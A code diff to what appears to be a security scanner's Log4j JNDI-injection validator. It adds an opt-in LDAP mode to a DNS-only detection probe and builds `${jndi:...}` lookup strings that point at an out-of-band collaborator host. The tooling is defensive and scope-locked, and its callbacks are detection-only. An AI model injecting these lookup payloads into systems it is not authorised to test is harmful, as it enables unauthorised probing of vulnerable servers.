@@ -6,8 +6,18 @@ handles, then performs the lookup. This leg places a lookup whose ONLY effect is
 DNS query: `${jndi:dns://<collaborator>:<udp port>/<token>}`. The JNDI DNS provider
 sends one query for `<token>` to the collaborator's UDP recorder
 (`harness/collaborator.py` `dns_endpoint`), which records the token and answers
-NXDOMAIN. Nothing is fetched, no LDAP or RMI server exists, no object or class is
-ever served, so the payload cannot load or execute code.
+NXDOMAIN. Nothing is fetched, no RMI server exists, no object or class is ever
+served, so the payload cannot load or execute code.
+
+Opt-in `ldap` mode (`validators.jndi_injection.modes`, default `[dns]`): for targets
+that refuse `jndi:dns` but resolve `jndi:ldap` (later Log4j 2.x defaults), the same
+points also get `${jndi:ldap://<collaborator>:<tcp port>/<token>}`. The collaborator's
+LDAP detection listener (`ldap_endpoint`) records the token the client's bind or
+search names and answers only bind success and searchResDone(noSuchObject): no
+entry, referral or attribute, so the client has nothing to load. Each mode has its
+own attack and control tokens per point; a mode that cannot run (its listener cannot
+be bound, or an external collaborator names no `ldap_port`) leaves a no-hit result
+inconclusive, never a negative.
 
 Confirmation is the collaborator's record of THIS attempt's attack token, nothing
 else: a callback carrying a token from another attempt, or a name that is no
@@ -53,14 +63,56 @@ _LOOPBACK = frozenset({"127.0.0.1", "localhost", "::1"})
 HEADER = "header"
 
 
-def lookup_payload(host: str, port: int, token: str) -> str:
-    """The detection lookup: a DNS query for `token` sent to host:port."""
-    return "${jndi:dns://%s:%d/%s}" % (host, port, token)
+MODES = ("dns", "ldap")
+DEFAULT_MODES = ("dns",)
+_MODE_EVIDENCE = {
+    "dns": "the collaborator recorded a DNS query for that attempt's unique token",
+    "ldap": "the collaborator's LDAP detection listener received a bind/search naming that "
+            "attempt's unique token (it answered with no entry, referral or attribute)",
+}
 
 
-def inert_value(host: str, port: int, token: str) -> str:
+def lookup_payload(host: str, port: int, token: str, scheme: str = "dns") -> str:
+    """The detection lookup: a DNS query (or an LDAP bind/search) for `token` sent
+    to host:port."""
+    return "${jndi:%s://%s:%d/%s}" % (scheme, host, port, token)
+
+
+def inert_value(host: str, port: int, token: str, scheme: str = "dns") -> str:
     """The held control: the same address and a token, with no lookup expression."""
-    return "dns://%s:%d/%s" % (host, port, token)
+    return "%s://%s:%d/%s" % (scheme, host, port, token)
+
+
+def normalize_modes(modes) -> tuple[str, ...]:
+    """The configured detection modes, validated: a non-empty subset of MODES."""
+    if modes is None:
+        return DEFAULT_MODES
+    if isinstance(modes, str) or not isinstance(modes, (list, tuple)):
+        raise ValueError("validators.jndi_injection.modes must be a list, e.g. [dns] or [dns, ldap]")
+    result: list[str] = []
+    for mode in modes:
+        mode = str(mode).strip().lower()
+        if mode not in MODES:
+            raise ValueError(f"validators.jndi_injection.modes: unknown mode {mode!r} "
+                             f"(allowed: {', '.join(MODES)})")
+        if mode not in result:
+            result.append(mode)
+    if not result:
+        raise ValueError("validators.jndi_injection.modes must name at least one mode")
+    return tuple(result)
+
+
+def ldap_unavailable_reason(settings) -> str:
+    """Why the LDAP detection listener cannot serve a target, from the settings
+    alone (no I/O), or ''. An external collaborator must name its TCP port: an
+    ephemeral port on the approved host is not a port the target network reaches."""
+    if settings is None:
+        return ""
+    host = (getattr(settings, "advertise_host", "") or "").lower()
+    if host not in _LOOPBACK and not getattr(settings, "ldap_port", 0):
+        return ("an external collaborator needs an explicit collaborator.ldap_port for the "
+                "LDAP detection listener")
+    return ""
 
 
 def callback_unavailable_reason(*, oob_enabled: bool, advertise_host: str | None,
@@ -80,6 +132,18 @@ def callback_unavailable_reason(*, oob_enabled: bool, advertise_host: str | None
     return ""
 
 
+def readiness_reason(*, oob_enabled: bool, settings, target_url: str, modes) -> str:
+    """The catalog readiness reason (no I/O): '' when at least one mode can run."""
+    why = callback_unavailable_reason(oob_enabled=oob_enabled, target_url=target_url,
+                                      advertise_host=getattr(settings, "advertise_host", None))
+    if why:
+        return why
+    modes = normalize_modes(modes)
+    if modes == ("ldap",):
+        return ldap_unavailable_reason(settings)
+    return ""
+
+
 class JndiInjectionValidator(Validator):
     name = "jndi_injection"
     finding_classes = {"jndi_injection", "jndi injection", "jndi lookup injection",
@@ -89,13 +153,14 @@ class JndiInjectionValidator(Validator):
 
     def __init__(self, *, allowed_hosts: list[str] | None = None, timeout: float = 10.0,
                  collaborator=None, run_context=None, oob_callbacks_enabled: bool = True,
-                 max_headers: int = 4, max_params: int = 4):
+                 max_headers: int = 4, max_params: int = 4, modes=DEFAULT_MODES):
         self.allowed_hosts = allowed_hosts or []
         self.timeout = timeout
         self._collab = collaborator
         self.oob_callbacks_enabled = bool(oob_callbacks_enabled)
         self.max_headers = max(0, min(int(max_headers), len(_LOGGED_HEADERS) + 1))
         self.max_params = max(0, int(max_params))
+        self.modes = normalize_modes(modes)
         self.run_context = run_context
 
     def collab(self):
@@ -128,6 +193,30 @@ class JndiInjectionValidator(Validator):
                 headers = []          # a per-parameter dispatch tests that input alone
         return [(HEADER, h) for h in headers] + list(params), coverage
 
+    def _endpoints(self, collab):
+        """({mode: (host, port)}, [why a mode cannot run]) for the configured modes.
+        Binds each mode's listener (lazily, once); never sends anything."""
+        endpoints: dict[str, tuple[str, int]] = {}
+        skipped: list[str] = []
+        for mode in self.modes:
+            getter = getattr(collab, f"{mode}_endpoint", None)
+            if getter is None:
+                skipped.append("the configured callback listener records no DNS lookups"
+                               if mode == "dns" else
+                               "the configured callback listener has no LDAP detection listener")
+                continue
+            if mode == "ldap":
+                why = ldap_unavailable_reason(getattr(collab, "settings", None))
+                if why:
+                    skipped.append(why)
+                    continue
+            try:
+                endpoints[mode] = getter()
+            except OSError as e:
+                label = "DNS recorder" if mode == "dns" else "LDAP detection listener"
+                skipped.append(f"the {label} could not start ({e.__class__.__name__})")
+        return endpoints, skipped
+
     async def validate(self, finding: Finding, exchange: HttpExchange) -> ValidationResult:
         from harness.scope_lock import host_in_scope
         if self.allowed_hosts and not host_in_scope(exchange.url, self.allowed_hosts, active_mode=True):
@@ -138,18 +227,15 @@ class JndiInjectionValidator(Validator):
         collab = self.collab() if self.oob_callbacks_enabled else None
         if collab is not None and _collab.listener_stopped(collab):
             return self._unavailable("callback listener is stopped")
-        endpoint = getattr(collab, "dns_endpoint", None)
         reason = callback_unavailable_reason(
             oob_enabled=self.oob_callbacks_enabled, target_url=exchange.url,
             advertise_host=getattr(collab, "advertise_host", None) or (
-                urlsplit(collab.url("x")).hostname if collab is not None else None),
-            records_dns=endpoint is not None)
+                urlsplit(collab.url("x")).hostname if collab is not None else None))
         if reason:
             return self._unavailable(reason)
-        try:
-            dns_host, dns_port = endpoint()
-        except OSError as e:
-            return self._unavailable(f"the DNS recorder could not start ({e.__class__.__name__})")
+        endpoints, skipped = self._endpoints(collab)
+        if not endpoints:
+            return self._unavailable("; ".join(skipped))
 
         method = (exchange.method or "GET").upper()
         base_headers = replay_headers(exchange)
@@ -207,22 +293,27 @@ class JndiInjectionValidator(Validator):
 
         # Every probe first -- per point the lookup, then its inert control, each
         # with its own token -- then one wait for the attack tokens.
-        probes: dict[str, tuple[str, str, object, str, object]] = {}
+        probes: dict[str, tuple[str, str, str, object, str, object]] = {}
         refused = False
         for loc, name in points:
-            attack_token, control_token = collab.token(), collab.token()
-            where = f"{loc} {name!r}"
-            url, headers, body = request_for(loc, name, lookup_payload(dns_host, dns_port, attack_token))
-            attack = await send(url, headers, body, f"lookup via {where}")
-            if attack[0] == "refused":
-                refused = True
-                break
-            url, headers, body = request_for(loc, name, inert_value(dns_host, dns_port, control_token))
-            control = await send(url, headers, body, f"inert control via {where}")
-            if attack[0] != "failed":
-                probes[attack_token] = (loc, name, attack, control_token, control)
-            if control[0] == "refused":
-                refused = True
+            for mode, (cb_host, cb_port) in endpoints.items():
+                attack_token, control_token = collab.token(), collab.token()
+                where = f"{loc} {name!r}"
+                url, headers, body = request_for(
+                    loc, name, lookup_payload(cb_host, cb_port, attack_token, mode))
+                attack = await send(url, headers, body, f"{mode} lookup via {where}")
+                if attack[0] == "refused":
+                    refused = True
+                    break
+                url, headers, body = request_for(
+                    loc, name, inert_value(cb_host, cb_port, control_token, mode))
+                control = await send(url, headers, body, f"inert {mode} control via {where}")
+                if attack[0] != "failed":
+                    probes[attack_token] = (loc, name, mode, attack, control_token, control)
+                if control[0] == "refused":
+                    refused = True
+                    break
+            if refused:
                 break
 
         def incomplete() -> ValidationResult:
@@ -233,7 +324,8 @@ class JndiInjectionValidator(Validator):
                 confidence=0.0, confirmed=False,
                 summary=f"JNDI lookup check incomplete: {len(unsent)} of {sends} send(s) got no "
                         f"response ({'; '.join(w for _, w in unsent[:4])}); not a negative result",
-                evidence=f"Placed a DNS-only JNDI lookup in {len(points)} point(s); {answered} "
+                evidence=f"Placed a detection-only JNDI lookup ({', '.join(endpoints)}) in "
+                         f"{len(points)} point(s); {answered} "
                          f"answered send(s) drew no attributable lookup, but a send that never "
                          f"reached the target cannot call back.")
 
@@ -241,7 +333,7 @@ class JndiInjectionValidator(Validator):
         hit = await _wait_for_any(collab, remaining, self.timeout) if remaining else None
         resolved_inert: list[str] = []
         while hit is not None:
-            loc, name, attack, control_token, control = probes[hit]
+            loc, name, mode, attack, control_token, control = probes[hit]
             where = f"{loc} {name!r}"
             if control[0] != "ok":
                 resolved_inert.append(f"{where}: its inert control got no response")
@@ -251,13 +343,13 @@ class JndiInjectionValidator(Validator):
                 proof = await self._proof(exchange, base_headers, attack, control, send)
                 return ValidationResult(
                     self.name, "confirmed", VULN_CLASS, confidence=0.95, confirmed=True,
-                    summary=f"JNDI lookup injection ({CWE}) confirmed: a ${{jndi:...}} lookup "
-                            f"placed in the {where} was evaluated by the server.",
-                    evidence=f"Placed `${{jndi:dns://<collaborator>/<token>}}` in the {where}; the "
-                             f"collaborator recorded a DNS query for that attempt's unique token. "
-                             f"The same request with an inert value (the address and a fresh "
-                             f"token, no lookup expression) drew no query. The lookup causes only "
-                             f"a DNS query; nothing is served or loaded.",
+                    summary=f"JNDI lookup injection ({CWE}) confirmed: a ${{jndi:{mode}:...}} "
+                            f"lookup placed in the {where} was evaluated by the server.",
+                    evidence=f"Placed `${{jndi:{mode}://<collaborator>/<token>}}` in the {where}; "
+                             f"{_MODE_EVIDENCE[mode]}. The same request with an inert value (the "
+                             f"address and a fresh token, no lookup expression) drew no "
+                             f"{'query' if mode == 'dns' else 'connection naming it'}. The lookup "
+                             f"is detection only; nothing is served or loaded.",
                     tested_parameters=tested_inputs(finding, [p for p in points if p[0] != HEADER]),
                 ).with_artifacts(**proof)
             remaining.remove(hit)
@@ -272,6 +364,14 @@ class JndiInjectionValidator(Validator):
                          "not explain.")
         if unsent or refused:
             return incomplete()
+        if skipped:
+            return ValidationResult(
+                self.name, "inconclusive", VULN_CLASS, confidence=0.0, confirmed=False,
+                summary=f"JNDI lookup check incomplete: no {', '.join(endpoints)} lookup observed, "
+                        f"but a configured mode did not run ({'; '.join(skipped)}); not a "
+                        f"negative result",
+                evidence=f"Placed a detection-only lookup ({', '.join(endpoints)}) in "
+                         f"{len(points)} point(s); no attempt token was recorded.")
         unavailable = _collab.unavailable_result(collab, exchange.url, self.name, VULN_CLASS)
         if unavailable is not None:
             return unavailable
@@ -279,8 +379,9 @@ class JndiInjectionValidator(Validator):
             self.name, "not_confirmed", VULN_CLASS, confidence=0.0, confirmed=False,
             summary="No JNDI lookup observed -- the tested headers and parameters do not "
                     "appear to be evaluated by a JNDI-capable logger",
-            evidence=f"Placed a DNS-only lookup in {len(points)} point(s); no DNS query for any "
-                     f"attempt token within one wait of {self.timeout:g} s."
+            evidence=f"Placed a detection-only lookup ({', '.join(endpoints)}) in {len(points)} "
+                     f"point(s); no DNS query or LDAP request for any attempt token within one "
+                     f"wait of {self.timeout:g} s."
                      + coverage_note(coverage, finding),
             control_outcome=coverage, tested_parameters=tested_inputs(
                 finding, [p for p in points if p[0] != HEADER]))
